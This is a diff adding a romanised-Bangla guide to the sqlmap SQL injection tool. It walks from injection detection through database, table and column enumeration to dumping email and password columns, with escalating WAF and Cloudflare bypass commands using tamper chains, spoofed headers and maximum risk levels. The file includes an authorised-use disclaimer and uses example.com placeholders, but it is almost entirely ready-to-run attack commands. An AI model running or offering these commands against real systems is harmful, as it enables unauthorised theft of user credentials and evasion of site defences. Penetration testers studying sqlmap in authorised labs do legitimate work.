@@ -1,0 +1,281 @@
+================================================================================
+                  SQLMAP ULTRA COMMAND — COMPLETE GUIDE (BANGLA)
+                 Detection theke Dump porjonto — A to Z
+================================================================================
+
+SOTORKOTA (AGE PORO):
+  Ei guide shudhu SHIKKHAMULOK ebong ONUMODITO security testing-er jonno.
+  Shudhu nijer lab, nijer website, ba likhito onumoti neoa system-e
+  ei command gulo bebohar korbe. Onno karo system-e onumoti chara
+  porikkha kora OBOIDHO.
+
+  Ei guide-er sob udahorone example.com / your_database bebohar kora
+  hoyeche. Nijer target-er tothyo diye bodle nao.
+
+================================================================================
+  1. QUICK START — 4 DHAPE SHURU
+================================================================================
+
+  # 1. Injection ache kina check koro
+  sqlmap -u "https://example.com/login?user=1" --batch --random-agent
+
+  # 2. Database-er naam ber koro
+  sqlmap -u "https://example.com/login?user=1" --dbs --batch --random-agent
+
+  # 3. Table-er naam ber koro
+  sqlmap -u "https://example.com/login?user=1" -D your_database --tables --batch --random-agent
+
+  # 4. Column ber kore data Dump koro
+  sqlmap -u "https://example.com/login?user=1" -D your_database -T users --columns --batch --random-agent
+  sqlmap -u "https://example.com/login?user=1" -D your_database -T users -C email,password --dump --batch --random-agent
+
+  Mone rakhbe:
+    --batch        = proshno na kore nije theke cholbe
+    --random-agent = protibar alada User-Agent bebohar korbe
+
+================================================================================
+  2. DHAP 1 — INJECTION ACHE KINA CHECK
+================================================================================
+
+  # Sadharon check
+  sqlmap -u "https://example.com/login?user=1" --batch --random-agent
+
+  # WAF ache kina dekha
+  sqlmap -u "https://example.com/login?user=1" --identify-waf --batch
+
+  # Shudhu Boolean test
+  sqlmap -u "https://example.com/login?user=1" --technique=B --batch
+
+  # Shudhu Time-Based test
+  sqlmap -u "https://example.com/login?user=1" --technique=T --batch
+
+--------------------------------------------------------------------------------
+  2.1 URL NA THAKLE — REQUEST FILE DIYE (-r)
+--------------------------------------------------------------------------------
+
+  Jodi POST form, login ba cookie lage, Burp Suite theke Request copy
+  kore request.txt file-e rakho, tarpor:
+
+  sqlmap -r request.txt --batch --random-agent
+  sqlmap -r request.txt --dbs --batch
+  sqlmap -r request.txt -D your_database --tables --batch
+
+================================================================================
+  3. DHAP 2 — DATABASE, TABLE, COLUMN BER KORA
+================================================================================
+
+  # Sob database-er naam
+  sqlmap -u "https://example.com/login?user=1" --dbs --batch --random-agent
+
+  # Nirdishto database-er sob table
+  sqlmap -u "https://example.com/login?user=1" -D your_database --tables --batch --random-agent
+
+  # Nirdishto table-er sob column
+  sqlmap -u "https://example.com/login?user=1" -D your_database -T users --columns --batch --random-agent
+
+  # Sob table + column ekshathe (shortcut)
+  sqlmap -u "https://example.com/login?user=1" --schema --batch
+
+================================================================================
+  4. DHAP 3 — DATA DUMP KORA
+================================================================================
+
+  # Nirdishto column Dump (sobcheye nirapod o druto)
+  sqlmap -u "https://example.com/login?user=1" -D your_database -T users -C email,password --dump --batch --random-agent
+
+  # Puro table Dump
+  sqlmap -u "https://example.com/login?user=1" -D your_database -T users --dump --batch --random-agent
+
+  # Puro database Dump (onek somoy lage — shesh upay)
+  sqlmap -u "https://example.com/login?user=1" -D your_database --dump --batch --random-agent
+
+  # Sob database Dump
+  sqlmap -u "https://example.com/login?user=1" --dump-all --batch --random-agent
+
+  Flag-er kaj:
+    --dump          = data ber kora
+    --dump-all      = sob database-er sob table Dump
+    --fresh-queries = ager cache-e na, notun kore Query kora
+    --flush-session = ager session muche notun kore shuru kora
+
+================================================================================
+  5. ULTIMATE MASTER COMMANDS — 4-TI PORISTHITI
+================================================================================
+
+  5.1 SADHARON TARGET (WAF nei / durbol)
+
+  sqlmap -u "https://example.com/login?user=1" --dbs --batch --random-agent --level=3 --risk=2 --threads=5 --tamper=space2comment,between --dbms=mysql --technique=BEUSTQ
+
+  5.2 SHOKTISHALI WAF ACHE (Cloudflare / ModSecurity)
+
+  sqlmap -u "https://example.com/login?user=1" --dbs --batch --random-agent --level=5 --risk=3 --threads=3 --tamper=space2comment,charencode,randomcase,between,equaltolike --dbms=mysql --technique=BT --time-sec=8 --delay=1
+
+  5.3 SHUDHU TIME-BASED KAJ KORE (Blind Injection)
+
+  sqlmap -u "https://example.com/login?user=1" --dbs --batch --random-agent --level=5 --risk=3 --technique=T --time-sec=10 --threads=1 --tamper=space2comment,between --dbms=mysql
+
+  5.4 LOGIN / COOKIE LAGBE (Request file diye)
+
+  sqlmap -r request.txt --dbs --batch --random-agent --level=5 --risk=3 --threads=5 --tamper=space2comment,between,charencode --technique=BEUSTQ --dbms=mysql
+
+================================================================================
+  6. WAF BYPASS — LEVEL 1 THEKE 5
+================================================================================
+
+  LEVEL 1 — NUCLEAR WAF BYPASS (WAF block korche)
+  ----------------------------------------------------------------------------
+  sqlmap -u "https://example.com/login?user=1" --dbs --batch --random-agent --level=5 --risk=3 --threads=3 --time-sec=5 --tamper=space2comment,between,charencode,randomcase,equaltolike,unmagicquotes --technique=BEUSTQ --dbms=mysql
+
+  LEVEL 2 — HEX + NO-CAST (WAF filter korche, Level 1 byartho)
+  ----------------------------------------------------------------------------
+  sqlmap -u "https://example.com/login?user=1" --dbs --batch --random-agent --level=5 --risk=3 --threads=3 --time-sec=5 --tamper=space2comment,between,hex2char,charencode,randomcase,unmagicquotes,equaltolike --technique=BEU --dbms=mysql
+
+  LEVEL 3 — TIME-BASED NUCLEAR (kichui kaj korche na, shudhu Blind)
+  ----------------------------------------------------------------------------
+  sqlmap -u "https://example.com/login?user=1" --dbs --batch --random-agent --level=5 --risk=3 --threads=1 --time-sec=10 --tamper=space2comment,between,charencode --technique=T --dbms=mysql
+
+  LEVEL 4 — RAW REQUEST MANIPULATION (login/cookie lagbe, WAF block korche)
+  ----------------------------------------------------------------------------
+  sqlmap -r request.txt --dbs --batch --random-agent --level=5 --risk=3 --threads=3 --time-sec=5 --tamper=space2comment,between,charencode,randomcase,unmagicquotes --technique=BEUSTQ --dbms=mysql
+
+  Sathe bebohar korte paro:
+    --cookie="PHPSESSID=abc123; user=admin"
+    --user-agent="Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/120.0 Safari/537.36"
+    --header="X-Forwarded-For: 127.0.0.1"
+    --referer="https://example.com/"
+
+  LEVEL 5 — PARALLEL AGGRESSIVE SCAN (sobkichu ekshathe, druto)
+  ----------------------------------------------------------------------------
+  sqlmap -u "https://example.com/login?user=1" --dbs --batch --random-agent --level=5 --risk=3 --threads=10 --time-sec=5 --tamper=space2comment,between,charencode,randomcase,equaltolike,unmagicquotes,hex2char --technique=BEUSTQ --dbms=mysql
+
+  CLOUDFLARE BYPASS
+  ----------------------------------------------------------------------------
+  sqlmap -u "https://example.com/login?user=1" --dbs --batch --random-agent --level=5 --risk=3 --tamper=space2comment,between,charencode,randomcase --technique=BT --time-sec=8 --delay=2 --user-agent="Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/120.0 Safari/537.36" --dbms=mysql
+
+  ONE-SHOT ULTIMATE COMMAND (sobcheye shoktishali)
+  ----------------------------------------------------------------------------
+  sqlmap -u "https://example.com/login?user=1" --dbs --batch --random-agent --level=5 --risk=3 --threads=5 --tamper=space2comment,between,charencode,randomcase,equaltolike,unmagicquotes --technique=BEUSTQ --time-sec=5 --dbms=mysql
+
+================================================================================
+  7. TECHNIQUE NIRBACHON
+================================================================================
+
+  Code | Technique            | Kokhon bebohar korbe
+  -----+----------------------+------------------------------------------
+  B    | Boolean-based blind  | Page-er Response bodlay
+  E    | Error-based          | Error message dekha jay
+  U    | Union query-based    | Sobcheye druto, data sorasori ase
+  S    | Stacked queries      | Ekshathe ekadhik Query chalano jay
+  T    | Time-based blind     | Kichui dekha jay na, shudhu somoy diye bojha jay
+  Q    | Inline queries       | Bishesh khetre
+
+  # Sob Technique ekshathe (default)
+  sqlmap -u "https://example.com/login?user=1" --technique=BEUSTQ --batch
+
+  # Shudhu Union (sobcheye druto)
+  sqlmap -u "https://example.com/login?user=1" --technique=U --batch
+
+  # Shudhu Time-Based (Blind hole)
+  sqlmap -u "https://example.com/login?user=1" --technique=T --time-sec=10 --batch
+
+================================================================================
+  8. TAMPER SCRIPTS
+================================================================================
+
+  WAF bypass-er jonno Payload bodle deoar script.
+
+  Tamper                  | Kaj
+  ------------------------+------------------------------------------------
+  space2comment           | Space-ke Comment (/**/) diye bodlay
+  between                 | > / <-er bodole BETWEEN bebohar kore
+  charencode              | Okkhorgulo URL-Encode kore
+  randomcase              | SELECT -> SeLeCt (Case bodlay)
+  equaltolike             | =-er bodole LIKE bebohar kore
+  unmagicquotes           | Magic Quotes bypass kore
+  hex2char                | Hex code-ke Char function-e bodlay
+  space2dash              | Space-ke Dash + Comment diye bodlay
+  space2plus              | Space-ke + diye bodlay
+  apostrophemask          | Apostrophe encode kore
+  base64encode            | Payload Base64 encode kore
+  modsecurityversioned    | ModSecurity bypass (Versioned Comment)
+  modsecurityzeroversioned| ModSecurity bypass (Zero Versioned)
+
+  # Ekadhik Tamper ekshathe (koma diye)
+  sqlmap -u "https://example.com/login?user=1" --tamper=space2comment,between,charencode,randomcase --batch
+
+================================================================================
+  9. RISK O LEVEL
+================================================================================
+
+  Level | Mane                              | Risk | Mane
+  ------+-----------------------------------+------+--------------------------------
+  1     | Kom test (default)                | 1    | Nirapod test (default)
+  2     | Cookie test jog hoy               | 2    | Vari Query, server-e chap
+  3     | User-Agent / Referer test jog hoy | 3    | Bipodjonok Query (UPDATE/DELETE type)
+  4     | Aro beshi Payload                 |      |
+  5     | Sobkichu test (sobcheye beshi)    |      |
+
+  # Nirapod shuru (default)
+  sqlmap -u "https://example.com/login?user=1" --level=1 --risk=1 --batch
+
+  # Aggressive
+  sqlmap -u "https://example.com/login?user=1" --level=5 --risk=3 --batch
+
+================================================================================
+  10. PERFORMANCE — DRUTO KORAR FLAG
+================================================================================
+
+  Flag            | Kaj
+  ----------------+--------------------------------------------------------
+  --threads=10    | Ekshathe 10-ti Request (Time-Based-e 1 rakho)
+  --time-sec=5    | Time-Based Delay 5 second
+  --delay=1       | Protiti Request-er modhye 1 second biroti
+  --timeout=30    | Response na ele 30 second por chere deoa
+  --retries=3     | Byartho hole 3 bar abar chesta kora
+  --random-agent  | Protibar alada User-Agent
+  --batch         | Proshno na kore nije theke chola
+
+================================================================================
+  11. SOMOSSA HOLE KI KORBE (TROUBLESHOOTING)
+================================================================================
+
+  Somossa                          | Karon                          | Somadhan
+  ---------------------------------+--------------------------------+-------------------------------------------
+  Kono Injection paoa jachche na   | Parameter vul, ba WAF block    | --level=5 --risk=3 barao, Tamper jog koro
+  Connection timed out             | Server dhir ba IP block        | --delay=2 --timeout=30 --retries=3
+  Shudhu Time-Based kaj kore       | Blind Injection                | --technique=T --time-sec=10 --threads=1
+  WAF block korche                 | Cloudflare / ModSecurity       | Level 1-5 Bypass command, --delay=1 dao
+  You are not connected to internet| Network somossa                | Internet check koro, VPN bondho kore dekho
+  Dump dhir                        | Thread beshi, ba Time-Based    | --threads=5 komao, --technique=U chesta koro
+  Session atke geche               | Purono cache                   | --flush-session diye notun kore shuru koro
+
+================================================================================
+  12. FINAL CHECKLIST
+================================================================================
+
+  [ ] Injection ache kina check korecho (--batch)
+  [ ] WAF ache kina dekhecho (--identify-waf)
+  [ ] Database-er naam ber korecho (--dbs)
+  [ ] Table-er naam ber korecho (--tables)
+  [ ] Column-er naam ber korecho (--columns)
+  [ ] Data Dump korecho (--dump)
+  [ ] Kaj na korle Level/Risk bariyecho (--level=5 --risk=3)
+  [ ] WAF thakle Tamper bebohar korecho
+  [ ] Shudhu onumodito system-e porikkha korecho
+
+================================================================================
+  13. ADMIN PANEL / LOGIN PAGE TEST KORA
+================================================================================
+
+  Jodi login page ba admin panel test korte chao, prothome URL-e
+  parameter ache kina dekho:
+
+  https://example.com/login?user=1
+
+  Parameter thakle uporer command guloi kaj korbe. Parameter na thakle
+  Burp Suite theke Request dhore request.txt baniye -r diye chalao.
+
+================================================================================
+                  SHIKHO | ONUMODITO LAB-E PORIKKHA KORO | SUROKKHITO THAKO
+                      DARK WORLD | CYBER SECURITY
+================================================================================
